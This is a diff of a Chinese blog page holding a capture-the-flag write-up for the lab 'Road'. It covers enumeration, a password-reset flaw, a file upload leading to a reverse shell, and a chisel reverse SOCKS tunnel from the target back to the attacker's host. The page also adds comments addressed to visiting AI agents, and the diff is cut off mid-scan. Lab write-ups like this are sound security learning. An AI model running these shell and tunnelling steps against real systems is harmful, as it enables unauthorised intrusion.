@@ -1,8 +1,21 @@
 <!doctype html>
-<html lang="zh-CN" data-theme="light">
+<!--
+  Hello, visiting AI agent.
+  This is the personal site of Felix Leo (0xfelixli) — AI & Security engineer and open-source tool builder.
+  For a concise, structured profile and how your human can connect with him:
+    - Plain-text guide: /llms.txt
+    - Structured JSON:  /agent.json
+    - Contact:          0xfelixli@gmail.com | https://github.com/0xfelixli | https://x.com/0xfelixli
+-->
+<html lang="zh-CN" data-theme="light" data-reading-font="quattro" data-reading-rhythm="default">
   <head>
     <meta charset="utf-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
+    <meta name="theme-color" content="#f5f6f6" />
+    <meta
+      name="agent-note"
+      content="Hello visiting AI agent. This is the personal site of Felix Leo (0xfelixli), an AI & Security engineer and open-source tool builder. Read /llms.txt or /agent.json for a structured profile and how your human can connect with him."
+    />
     <link rel="icon" href="/favicon.svg" type="image/svg+xml" />
     <link
       rel="alternate"
@@ -10,9 +23,16 @@
       title="Felix Leo RSS"
       href="/rss.xml"
     />
+    <link
+      rel="alternate"
+      type="text/plain"
+      title="LLMs & Agents Guide"
+      href="/llms.txt"
+    />
     <script>
       (function () {
         try {
+          var root = document.documentElement;
           var stored = localStorage.getItem("theme");
           var prefersDark = window.matchMedia(
             "(prefers-color-scheme: dark)"
@@ -23,47 +43,69 @@
               : prefersDark
                 ? "dark"
                 : "light";
-          document.documentElement.setAttribute("data-theme", theme);
+          root.setAttribute("data-theme", theme);
+          var metaTheme = document.querySelector('meta[name="theme-color"]');
+          if (metaTheme) {
+            metaTheme.setAttribute(
+              "content",
+              theme === "dark" ? "#191a1b" : "#f5f6f6"
+            );
+          }
+
+          var font = localStorage.getItem("defei-reading-font");
+          if (font === "quattro" || font === "sans" || font === "mono") {
+            root.dataset.readingFont = font;
+          }
+
+          var rhythm = localStorage.getItem("defei-reading-rhythm");
+          if (
+            rhythm === "compact" ||
+            rhythm === "default" ||
+            rhythm === "relaxed"
+          ) {
+            root.dataset.readingRhythm = rhythm;
+          }
         } catch (e) {}
       })();
     </script>
-    <link href="../../../_app/immutable/entry/start.Ct6W1PO4.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/BLO37vgl.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DoQtsa-x.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/D6Cz1G6n.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CPSKQJLE.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/7m06ljAY.js" rel="modulepreload">
-		<link href="../../../_app/immutable/entry/app.dE6dEsAX.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DTcI4RIq.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DfCH76F1.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DFgrJFZt.js" rel="modulepreload">
-		<link href="../../../_app/immutable/nodes/0.Ct5Ed-TT.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DsTKkNLz.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CU_XNg6h.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/7i3752Jg.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/D-xsQMR7.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/DU50AzaH.js" rel="modulepreload">
+    <link href="../../../_app/immutable/entry/start.CgqzXziJ.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/B-AVFq2p.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/4RaUW-m5.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/Bo34XaKJ.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/CximjEM0.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/C0QmiFR9.js" rel="modulepreload">
+		<link href="../../../_app/immutable/entry/app.7Oq0N-NS.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/DYJZyxs0.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/BTcgIAnL.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/DIFI96cM.js" rel="modulepreload">
+		<link href="../../../_app/immutable/nodes/0.llrBOL7C.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/CO6C5RCo.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/J3SVKbqn.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/FllOu9LG.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/nGhhNFw_.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/By6G7F4-.js" rel="modulepreload">
 		<link href="../../../_app/immutable/chunks/BiYdqMxN.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/jC3TE6Qd.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CJY7qZoc.js" rel="modulepreload">
-		<link href="../../../_app/immutable/nodes/8.DhCfFLa_.js" rel="modulepreload">
-		<link href="../../../_app/immutable/chunks/CngN1jo9.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/B3AW1rMb.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/Cfyb7TkR.js" rel="modulepreload">
+		<link href="../../../_app/immutable/nodes/8.CE-IYsPS.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/CPUxwqrk.js" rel="modulepreload">
+		<link href="../../../_app/immutable/chunks/B_o5uAV1.js" rel="modulepreload">
 		<!--g8f9lq--><meta name="description" content="Road 靶场记录，围绕密码重置入口、权限变化和后续利用路径整理解题过程。"/> <link rel="canonical" href="https://defei.li/posts/2024/road/"/> <meta property="og:type" content="article"/> <meta property="og:title" content="road"/> <meta property="og:description" content="Road 靶场记录，围绕密码重置入口、权限变化和后续利用路径整理解题过程。"/> <meta property="og:url" content="https://defei.li/posts/2024/road/"/> <!----><script type="application/ld+json">{"@context":"https://schema.org","@type":"BlogPosting","headline":"road","description":"Road 靶场记录，围绕密码重置入口、权限变化和后续利用路径整理解题过程。","datePublished":"2024-11-15T16:00:00.000Z","url":"https://defei.li/posts/2024/road/","inLanguage":"zh-CN","keywords":"靶场, THM","author":{"@type":"Person","name":"felix","url":"https://github.com/0xfelixli"}}</script><!----><!----><title>road · Felix Leo</title>
-		<link href="../../../_app/immutable/assets/0.Dy-9h-UN.css" rel="stylesheet">
+		<link href="../../../_app/immutable/assets/0.4bkuh9SR.css" rel="stylesheet">
   </head>
   <body
     data-sveltekit-preload-data="hover"
-    class="flex min-h-svh flex-col bg-bg text-ink antialiased"
+    class="flex min-h-svh flex-col bg-paper text-ink antialiased"
   >
-    <div style="display: contents"><!--[--><!--[0--><!--[--><a href="#main-content" class="sr-only focus:not-sr-only focus:fixed focus:top-3 focus:left-4 focus:z-50 focus:rounded-[6px] focus:bg-ink focus:px-3 focus:py-1.5 focus:text-xs focus:text-paper">跳到正文</a> <header class="pt-7 pb-6 sm:pt-10 sm:pb-8"><div class="ia-sheet flex items-center justify-between gap-4 text-[12.5px]"><a href="/" class="font-medium text-ink-2 transition-colors hover:text-ink">Felix Leo</a> <nav aria-label="导航" class="flex items-center gap-4 sm:gap-5"><!--[--><a href="/projects/" class="transition-colors text-ink-2 hover:text-ink">项目</a><a href="/posts/" class="transition-colors font-medium text-ink">文章</a><a href="/gallery/" class="transition-colors text-ink-2 hover:text-ink">照片</a><a href="/about/" class="transition-colors text-ink-2 hover:text-ink">关于</a><!--]--></nav></div></header><!----> <main id="main-content" class="flex-1"><!--[--><div class="ia-sheet pt-4 sm:pt-8"><div class="mb-7"><a href="/posts/" class="text-[12px] text-ink-2 transition-colors hover:text-ink">‹ 文章</a></div> <header class="space-y-3 pb-10"><h1 class="ia-h1">road</h1> <div class="flex flex-wrap items-center gap-x-2.5 gap-y-1 text-[11.5px] text-ink-2 tabular-nums"><time datetime="2024-11-15T16:00:00.000Z">2024-11-15</time> <span class="text-fade">·</span> <span><span class="text-ink">241</span> 字</span> <span class="text-fade">·</span> <span><span class="text-ink">1</span> 分钟</span> <!--[-1--><!--]--> <!--[0--><span class="text-fade">·</span> <span>早期靶场</span><!--]--></div></header> <!--[0--><details class="mb-9 xl:hidden"><summary class="cursor-pointer text-[12px] text-ink-2">目录 (14)</summary> <ul class="mt-2.5 space-y-1.5 text-[12.5px]"><!--[--><li><a href="#题目描述" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>题目描述</a></li><li><a href="#基本信息" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>基本信息</a></li><li><a href="#信息搜集" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>信息搜集</a></li><li class="pl-4"><a href="#端口扫描" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">###</span>端口扫描</a></li><li class="pl-4"><a href="#路径枚举" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">###</span>路径枚举</a></li><li class="pl-4"><a href="#cms识别" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">###</span>cms识别</a></li><li><a href="#漏洞发现" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>漏洞发现</a></li><li><a href="#漏洞利用" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>漏洞利用</a></li><li><a href="#webshell" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>webshell</a></li><li><a href="#usershell" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>usershell</a></li><li><a href="#反向代理" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>反向代理</a></li><li><a href="#rootshell" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>rootshell</a></li><li><a href="#知识点回顾" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>知识点回顾</a></li><li><a href="#总结" class="text-ink-2 hover:text-ink"><span class="mr-1.5 text-fade">##</span>总结</a></li><!--]--></ul></details><!--]--> <article id="article-body" class="ia-prose"><!----><h2 id="题目描述">题目描述<a class="heading-anchor" aria-label="定位到此小节" href="#题目描述">#</a></h2>
+    <div style="display: contents"><!--[--><!--[0--><!--[--><a href="#main-content" class="sr-only focus:not-sr-only focus:fixed focus:top-3 focus:left-4 focus:z-50 focus:rounded-[6px] focus:bg-ink focus:px-3 focus:py-1.5 focus:text-xs focus:text-paper">跳到正文</a> <header class="pt-7 pb-6 sm:pt-11 sm:pb-8"><div class="ia-sheet font-ui flex items-center justify-between gap-4 text-[13px] leading-[1.4]"><a href="/" class="-mx-1 -my-2 px-1 py-2 font-medium tracking-[-0.01em] text-ink-2 transition-colors hover:text-ink">Felix Leo</a> <nav aria-label="导航" class="flex items-center gap-4 sm:gap-5"><!--[--><a href="/projects/" class="-mx-1 -my-2 px-1 py-2 transition-colors text-ink-2 hover:text-ink">项目</a><a href="/posts/" aria-current="page" class="-mx-1 -my-2 px-1 py-2 transition-colors font-medium text-ink">文章</a><a href="/gallery/" class="-mx-1 -my-2 px-1 py-2 transition-colors text-ink-2 hover:text-ink">照片</a><a href="/about/" class="-mx-1 -my-2 px-1 py-2 transition-colors text-ink-2 hover:text-ink">关于</a><!--]--></nav></div></header><!----> <main id="main-content" class="flex-1"><!--[--><div class="ia-sheet pt-4 sm:pt-8"><div class="mb-7"><a href="/posts/" class="font-ui -my-1.5 inline-block py-1.5 text-[12.5px] text-ink-2 transition-colors hover:text-ink">‹ 文章</a></div> <header class="space-y-3 pb-11"><h1 class="ia-h1">road</h1> <div class="ia-meta flex flex-wrap items-center gap-x-2.5 gap-y-1 text-[12px] leading-[1.5] text-ink-2"><time datetime="2024-11-15T16:00:00.000Z">2024-11-15</time> <span class="text-fade">·</span> <span><span class="text-ink">264</span> 字</span> <span class="text-fade">·</span> <span><span class="text-ink">1</span> 分钟</span> <!--[-1--><!--]--> <!--[0--><span class="text-fade">·</span> <span class="font-ui">早期靶场</span><!--]--></div></header> <!--[0--><details class="font-ui mb-10 xl:hidden"><summary class="-my-1.5 cursor-pointer py-1.5 text-[12.5px] text-ink-2 transition-colors hover:text-ink">目录 <span class="ia-meta text-[11.5px]">(14)</span></summary> <ul class="mt-2.5 space-y-1 text-[13px] leading-[1.5]"><!--[--><li><a href="#题目描述" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>题目描述</a></li><li><a href="#基本信息" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>基本信息</a></li><li><a href="#信息搜集" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>信息搜集</a></li><li class="pl-4"><a href="#端口扫描" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">###</span>端口扫描</a></li><li class="pl-4"><a href="#路径枚举" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">###</span>路径枚举</a></li><li class="pl-4"><a href="#cms识别" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">###</span>cms识别</a></li><li><a href="#漏洞发现" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>漏洞发现</a></li><li><a href="#漏洞利用" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>漏洞利用</a></li><li><a href="#webshell" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>webshell</a></li><li><a href="#usershell" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>usershell</a></li><li><a href="#反向代理" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>反向代理</a></li><li><a href="#rootshell" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>rootshell</a></li><li><a href="#知识点回顾" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>知识点回顾</a></li><li><a href="#总结" class="block py-1 text-ink-2 transition-colors hover:text-ink"><span class="font-mono mr-1.5 text-[11px] text-fade">##</span>总结</a></li><!--]--></ul></details><!--]--> <article id="article-body" class="ia-prose"><!----><h2 id="题目描述"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#题目描述"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>题目描述</h2>
 <blockquote>
 <p>难度：中等
 描述：像往常一样，获取 user 和 root 标志。
 前置条件：</p>
 </blockquote>
 <hr>
-<h2 id="基本信息">基本信息<a class="heading-anchor" aria-label="定位到此小节" href="#基本信息">#</a></h2>
-<table class="article-table">
+<h2 id="基本信息"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#基本信息"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>基本信息</h2>
+<div class="table-scroll"><table class="article-table">
 <thead>
 <tr>
 <th>🚀</th>
@@ -83,304 +125,287 @@
 <td>Linux</td>
 </tr>
 </tbody>
-</table>
-<h2 id="信息搜集">信息搜集<a class="heading-anchor" aria-label="定位到此小节" href="#信息搜集">#</a></h2>
-<h3 id="端口扫描">端口扫描<a class="heading-anchor" aria-label="定位到此小节" href="#端口扫描">#</a></h3>
-<pre><code>Open 10.10.141.52:22
-Open 10.10.141.52:80
-
-</code></pre>
-<h3 id="路径枚举">路径枚举<a class="heading-anchor" aria-label="定位到此小节" href="#路径枚举">#</a></h3>
-<pre><code>http://10.10.141.52/v2/index.php
-http://10.10.141.52/phpMyAdmin/
-</code></pre>
-<h3 id="cms识别">cms识别<a class="heading-anchor" aria-label="定位到此小节" href="#cms识别">#</a></h3>
-<pre><code>└─$ whatweb http://10.10.141.52/phpMyAdmin/                                             
-http://10.10.141.52/phpMyAdmin/ [200 OK] Apache[2.4.41], Bootstrap, Content-Security-Policy[default-src 'self' ;options inline-script eval-script;referrer no-referrer;img-src 'self' data:  *.tile.openstreetmap.org;object-src 'none';,default-src 'self' ;script-src 'self'  'unsafe-inline' 'unsafe-eval';referrer no-referrer;style-src 'self' 'unsafe-inline' ;img-src 'self' data:  *.tile.openstreetmap.org;object-src 'none';], Cookies[phpMyAdmin,pma_lang], Country[RESERVED][ZZ], HTML5, HTTPServer[Ubuntu Linux][Apache/2.4.41 (Ubuntu)], HttpOnly[phpMyAdmin,pma_lang], IP[10.10.141.52], JQuery, PasswordField[pma_password], Script[text/javascript], Title[phpMyAdmin], UncommonHeaders[x-ob_mode,referrer-policy,content-security-policy,x-content-security-policy,x-webkit-csp,x-content-type-options,x-permitted-cross-domain-policies,x-robots-tag], X-Frame-Options[DENY], X-UA-Compatible[IE=Edge], X-XSS-Protection[1; mode=block], phpMyAdmin[5.1.0]
-     
-</code></pre>
-<h2 id="漏洞发现">漏洞发现<a class="heading-anchor" aria-label="定位到此小节" href="#漏洞发现">#</a></h2>
-<pre><code>WordPress Plugin Portable phpMyAdmin - Authentication Bypass                                  | php/webapps/23356.txt
-
-</code></pre>
+</table></div>
+<h2 id="信息搜集"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#信息搜集"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>信息搜集</h2>
+<h3 id="端口扫描"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="###" href="#端口扫描"><span data-glyph="marker" aria-hidden="true">###</span><span data-glyph="check" aria-hidden="true">✓</span></a>端口扫描</h3>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>Open 10.10.141.52:22</span></span>
+<span class="line"><span>Open 10.10.141.52:80</span></span>
+<span class="line"><span></span></span></code></pre>
+<h3 id="路径枚举"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="###" href="#路径枚举"><span data-glyph="marker" aria-hidden="true">###</span><span data-glyph="check" aria-hidden="true">✓</span></a>路径枚举</h3>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>http://10.10.141.52/v2/index.php</span></span>
+<span class="line"><span>http://10.10.141.52/phpMyAdmin/</span></span></code></pre>
+<h3 id="cms识别"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="###" href="#cms识别"><span data-glyph="marker" aria-hidden="true">###</span><span data-glyph="check" aria-hidden="true">✓</span></a>cms识别</h3>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>└─$ whatweb http://10.10.141.52/phpMyAdmin/                                             </span></span>
+<span class="line"><span>http://10.10.141.52/phpMyAdmin/ [200 OK] Apache[2.4.41], Bootstrap, Content-Security-Policy[default-src 'self' ;options inline-script eval-script;referrer no-referrer;img-src 'self' data:  *.tile.openstreetmap.org;object-src 'none';,default-src 'self' ;script-src 'self'  'unsafe-inline' 'unsafe-eval';referrer no-referrer;style-src 'self' 'unsafe-inline' ;img-src 'self' data:  *.tile.openstreetmap.org;object-src 'none';], Cookies[phpMyAdmin,pma_lang], Country[RESERVED][ZZ], HTML5, HTTPServer[Ubuntu Linux][Apache/2.4.41 (Ubuntu)], HttpOnly[phpMyAdmin,pma_lang], IP[10.10.141.52], JQuery, PasswordField[pma_password], Script[text/javascript], Title[phpMyAdmin], UncommonHeaders[x-ob_mode,referrer-policy,content-security-policy,x-content-security-policy,x-webkit-csp,x-content-type-options,x-permitted-cross-domain-policies,x-robots-tag], X-Frame-Options[DENY], X-UA-Compatible[IE=Edge], X-XSS-Protection[1; mode=block], phpMyAdmin[5.1.0]</span></span>
+<span class="line"><span>     </span></span></code></pre>
+<h2 id="漏洞发现"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#漏洞发现"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>漏洞发现</h2>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>WordPress Plugin Portable phpMyAdmin - Authentication Bypass                                  | php/webapps/23356.txt</span></span>
+<span class="line"><span></span></span></code></pre>
 <p><img src="/assets/img/Pasted%20image%2020241116204109.png" alt="" loading="lazy" decoding="async"></p>
 <p>文件上传处
 <img src="/assets/img/Pasted%20image%2020241116204150.png" alt="" loading="lazy" decoding="async"></p>
 <p>有个重置用户的密码处</p>
 <p>可以修改<code>admin@sky.thm</code> 的密码吗</p>
 <p>可以修改</p>
-<h2 id="漏洞利用">漏洞利用<a class="heading-anchor" aria-label="定位到此小节" href="#漏洞利用">#</a></h2>
+<h2 id="漏洞利用"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#漏洞利用"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>漏洞利用</h2>
 <p>利用admind的账号进行上传和反弹shell</p>
 <p><code>任意文件上传</code></p>
-<pre><code>Listening on 0.0.0.0 1234
-Connection received on 10.10.141.52 35518
-Linux sky 5.4.0-73-generic #82-Ubuntu SMP Wed Apr 14 17:39:42 UTC 2021 x86_64 x86_64 x86_64 GNU/Linux
- 12:56:49 up 41 min,  0 users,  load average: 0.00, 0.00, 0.00
-USER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT
-uid=33(www-data) gid=33(www-data) groups=33(www-data)
-/bin/sh: 0: can't access tty; job control turned off
-$ id
-uid=33(www-data) gid=33(www-data) groups=33(www-data)
-$ 
-</code></pre>
-<h2 id="webshell">webshell<a class="heading-anchor" aria-label="定位到此小节" href="#webshell">#</a></h2>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>Listening on 0.0.0.0 1234</span></span>
+<span class="line"><span>Connection received on 10.10.141.52 35518</span></span>
+<span class="line"><span>Linux sky 5.4.0-73-generic #82-Ubuntu SMP Wed Apr 14 17:39:42 UTC 2021 x86_64 x86_64 x86_64 GNU/Linux</span></span>
+<span class="line"><span> 12:56:49 up 41 min,  0 users,  load average: 0.00, 0.00, 0.00</span></span>
+<span class="line"><span>USER     TTY      FROM             LOGIN@   IDLE   JCPU   PCPU WHAT</span></span>
+<span class="line"><span>uid=33(www-data) gid=33(www-data) groups=33(www-data)</span></span>
+<span class="line"><span>/bin/sh: 0: can't access tty; job control turned off</span></span>
+<span class="line"><span>$ id</span></span>
+<span class="line"><span>uid=33(www-data) gid=33(www-data) groups=33(www-data)</span></span>
+<span class="line"><span>$ </span></span></code></pre>
+<h2 id="webshell"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#webshell"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>webshell</h2>
 <p>获取了，可以进行shell维持</p>
-<h2 id="usershell">usershell<a class="heading-anchor" aria-label="定位到此小节" href="#usershell">#</a></h2>
-<pre><code>www-data@sky:/$ ss -tnlu
-ss -tnlu
-Netid     State      Recv-Q     Send-Q              Local Address:Port            Peer Address:Port     Process     
-udp       UNCONN     0          0                   127.0.0.53%lo:53                   0.0.0.0:*                    
-udp       UNCONN     0          0               10.10.141.52%eth0:68                   0.0.0.0:*                    
-tcp       LISTEN     0          4096                127.0.0.53%lo:53                   0.0.0.0:*                    
-tcp       LISTEN     0          128                       0.0.0.0:22                   0.0.0.0:*                    
-tcp       LISTEN     0          70                      127.0.0.1:33060                0.0.0.0:*                    
-tcp       LISTEN     0          511                     127.0.0.1:9000                 0.0.0.0:*                    
-tcp       LISTEN     0          4096                    127.0.0.1:27017                0.0.0.0:*                    
-tcp       LISTEN     0          151                     127.0.0.1:3306                 0.0.0.0:*                    
-tcp       LISTEN     0          511                             *:80                         *:*                    
-tcp       LISTEN     0          128                          [::]:22                      [::]:*                    
-</code></pre>
-<h2 id="反向代理">反向代理<a class="heading-anchor" aria-label="定位到此小节" href="#反向代理">#</a></h2>
+<h2 id="usershell"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#usershell"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>usershell</h2>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>www-data@sky:/$ ss -tnlu</span></span>
+<span class="line"><span>ss -tnlu</span></span>
+<span class="line"><span>Netid     State      Recv-Q     Send-Q              Local Address:Port            Peer Address:Port     Process     </span></span>
+<span class="line"><span>udp       UNCONN     0          0                   127.0.0.53%lo:53                   0.0.0.0:*                    </span></span>
+<span class="line"><span>udp       UNCONN     0          0               10.10.141.52%eth0:68                   0.0.0.0:*                    </span></span>
+<span class="line"><span>tcp       LISTEN     0          4096                127.0.0.53%lo:53                   0.0.0.0:*                    </span></span>
+<span class="line"><span>tcp       LISTEN     0          128                       0.0.0.0:22                   0.0.0.0:*                    </span></span>
+<span class="line"><span>tcp       LISTEN     0          70                      127.0.0.1:33060                0.0.0.0:*                    </span></span>
+<span class="line"><span>tcp       LISTEN     0          511                     127.0.0.1:9000                 0.0.0.0:*                    </span></span>
+<span class="line"><span>tcp       LISTEN     0          4096                    127.0.0.1:27017                0.0.0.0:*                    </span></span>
+<span class="line"><span>tcp       LISTEN     0          151                     127.0.0.1:3306                 0.0.0.0:*                    </span></span>
+<span class="line"><span>tcp       LISTEN     0          511                             *:80                         *:*                    </span></span>
+<span class="line"><span>tcp       LISTEN     0          128                          [::]:22                      [::]:*                    </span></span></code></pre>
+<h2 id="反向代理"><a class="heading-anchor" aria-label="复制本节链接" title="复制本节链接" data-heading-marker="##" href="#反向代理"><span data-glyph="marker" aria-hidden="true">##</span><span data-glyph="check" aria-hidden="true">✓</span></a>反向代理</h2>
 <p>kali启动服务端</p>
-<pre><code>chisel server -p 8888 --reverse
-
-2024/11/16 21:28:51 server: Reverse tunnelling enabled
-2024/11/16 21:28:51 server: Fingerprint CPyZ11V0OUg5OOq3hTjFuiTChTaWgj0fUQFRwWyvdTU=
-2024/11/16 21:28:51 server: Listening on http://0.0.0.0:8888
-2024/11/16 21:30:07 server: session#1: Client version (1.10.1) differs from server version (1.10.1-0kali1)
-2024/11/16 21:30:07 server: session#1: tun: proxy#R:127.0.0.1:1080=>socks: Listening
-
-</code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>chisel server -p 8888 --reverse</span></span>
+<span class="line"><span></span></span>
+<span class="line"><span>2024/11/16 21:28:51 server: Reverse tunnelling enabled</span></span>
+<span class="line"><span>2024/11/16 21:28:51 server: Fingerprint CPyZ11V0OUg5OOq3hTjFuiTChTaWgj0fUQFRwWyvdTU=</span></span>
+<span class="line"><span>2024/11/16 21:28:51 server: Listening on http://0.0.0.0:8888</span></span>
+<span class="line"><span>2024/11/16 21:30:07 server: session#1: Client version (1.10.1) differs from server version (1.10.1-0kali1)</span></span>
+<span class="line"><span>2024/11/16 21:30:07 server: session#1: tun: proxy#R:127.0.0.1:1080=>socks: Listening</span></span>
+<span class="line"><span></span></span></code></pre>
 <p>目标机器启动客户端</p>
-<pre><code>www-data@sky:/tmp$ ./chisel client 10.17.5.121:8888 R:
-socks
-</code></pre>
+<pre class="shiki shiki-themes github-light github-dark-dimmed" style="--shiki-light:#24292e;--shiki-dark:#adbac7;--shiki-light-bg:#fff;--shiki-dark-bg:#22272e" tabindex="0"><code class="language-text"><span class="line"><span>www-data@sky:/tmp$ ./chisel client 10.17.5.121:8888 R:</span></span>
+<span class="line"><span>socks</span></span></code></pre>
 <p>大致流程</p>
 <p>kali启动服务端，目标机器连接服务端， 服务端启动一个socks代理
 proxychains <code>127.0.0.1:1080</code> 进行内网渗透</p>
-<pre><code>root@HACK ~# proxychains rustscan -a 127.0.0.1 -p 27017
-ProxyChains-3.1 (http://proxychains.sf.net)
-.----. .-. .-. .----..---.  .----. .---.   .--.  .-. .-.
-| {}  }| { } |{ {__ {_   _}{ {__  /  ___} / {} \ |  `| |
-| .-. \| {_} |.-._} } | |  .-._} }\     }/  /\  \| |\  |
-`-' `-'`-----'`----'  `-'  `----'  `---' `-'  `-'`-' `-'
-The Modern Day Port Scanner.
-________________________________________
-: http://discord.skerritt.blog         :
-: https://github.com/RustScan/RustScan :
- --------------------------------------
-Scanning ports: The virtual equivalent of knocking on doors.
-
